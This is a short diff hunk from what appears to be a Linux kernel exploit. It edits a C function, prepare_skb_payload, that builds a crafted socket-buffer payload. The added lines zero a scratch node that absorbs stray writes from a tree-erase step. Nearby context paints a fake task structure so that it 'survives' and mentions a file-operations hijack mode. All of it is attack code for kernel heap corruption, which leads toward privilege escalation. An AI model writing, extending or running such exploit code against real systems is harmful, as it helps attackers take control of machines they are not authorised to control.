@@ -707,6 +707,11 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     unsigned char *p = skb_buf + chunk + SKB_FRAG_BIAS;
 
     put32(p, LOCK_OFF + 0x00, 0);
+    /* k40-shape erase-parent scratch node (zeroed; content irrelevant,
+     * writes land here by design) */
+    for (size_t z = 0; z < 0x40; z += 8) {
+      put64(p, LOCK_OFF + 0x200 + z, 0);
+    }
     /* unconditional fake_task survival paints (k40 finding #11: these
      * must be painted in FOPS mode too, before the mode branch) */
     put32(p, FAKE_TASK_OFF + FAKE_TASK_USAGE_OFF, 0x100);
